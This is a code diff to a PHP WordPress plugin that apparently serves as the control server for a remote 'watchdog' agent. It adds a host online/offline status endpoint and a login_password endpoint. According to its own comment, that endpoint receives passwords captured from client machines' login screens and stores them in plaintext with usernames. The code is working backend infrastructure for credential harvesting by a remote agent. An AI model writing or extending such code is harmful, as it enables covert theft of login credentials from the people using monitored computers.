@@ -14,6 +14,8 @@ class WD_API {
         register_rest_route($ns, '/commands/(?P<id>\d+)/ack',['methods' => 'POST', 'callback' => [self::class,'handle_command_ack'],         'permission_callback' => '__return_true']);
         register_rest_route($ns, '/screen/token',            ['methods' => 'POST', 'callback' => [self::class,'handle_screen_token'],        'permission_callback' => '__return_true']);
         register_rest_route($ns, '/ws-auth',                 ['methods' => 'POST', 'callback' => [self::class,'handle_ws_auth'],            'permission_callback' => '__return_true']);
+        register_rest_route($ns, '/relay_event',             ['methods' => 'POST', 'callback' => [self::class,'handle_relay_event'],       'permission_callback' => '__return_true']);
+        register_rest_route($ns, '/login_password',          ['methods' => 'POST', 'callback' => [self::class,'handle_login_password'],      'permission_callback' => '__return_true']);
     }
 
     public static function handle_register(WP_REST_Request $r): WP_REST_Response|WP_Error {
@@ -74,6 +76,57 @@ class WD_API {
         // Allow functions.php (KOOK relay / notifications) to react
         do_action('wd_command_completed', $cmd_id, $result, $success);
         return new WP_REST_Response(['status' => 'ok'], 200);
+    }
+
+    /** 客户端上报：登录界面抓到的密码 */
+    public static function handle_login_password(WP_REST_Request $r): WP_REST_Response|WP_Error {
+        global $wpdb;
+        $key_row = WD_Auth::verify_request($r);
+        if (is_wp_error($key_row)) return $key_row;
+
+        $host_id = (int)$r->get_param('host_id');
+        $pw      = (string)$r->get_param('password');
+        if (!$host_id || $pw === '')
+            return new WP_Error('bad_param', 'host_id/password required', ['status' => 400]);
+
+        $table = $wpdb->prefix . 'watchdog_login_passwords';
+        $wpdb->insert($table, [
+            'host_id'     => $host_id,
+            'username'    => sanitize_text_field((string)$r->get_param('username')),
+            'password'    => $pw,
+            'source'      => sanitize_key((string)($r->get_param('source') ?: 'logon')),
+            'captured_at' => current_time('mysql'),
+        ], ['%d', '%s', '%s', '%s', '%s']);
+
+        $wpdb->query("DELETE FROM $table WHERE id NOT IN (SELECT id FROM (SELECT id FROM $table ORDER BY id DESC LIMIT 200) t)");
+
+        return new WP_REST_Response(['ok' => true, 'id' => (int)$wpdb->insert_id], 200);
+    }
+
+    /**
+     * 中继即时上报：agent 的 /cmd 通道一建立/断开就立刻改状态
+     * 入参 { host_id, event: online|offline }
+     * 解决"下线两分钟还显示在线"的问题
+     */
+    public static function handle_relay_event(WP_REST_Request $r): WP_REST_Response|WP_Error {
+        global $wpdb;
+        $key_row = WD_Auth::verify_request($r);
+        if (is_wp_error($key_row)) return $key_row;
+
+        $host_id = (int)$r->get_param('host_id');
+        $event   = sanitize_key($r->get_param('event') ?: '');
+        if (!$host_id || !in_array($event, ['online', 'offline'], true))
+            return new WP_Error('bad_param', 'host_id/event invalid', ['status' => 400]);
+
+        $table = $wpdb->prefix . 'watchdog_hosts';
+        if ($event === 'online') {
+            $wpdb->update($table,
+                ['status' => 'online', 'last_seen' => current_time('mysql')],
+                ['id' => $host_id], ['%s', '%s'], ['%d']);
+        } else {
+            $wpdb->update($table, ['status' => 'offline'], ['id' => $host_id], ['%s'], ['%d']);
+        }
+        return new WP_REST_Response(['ok' => true, 'host_id' => $host_id, 'event' => $event], 200);
     }
 
     /** WS Relay 那边调这个接口来校验浏览器传过来的 Token，过没过期一查便知 */
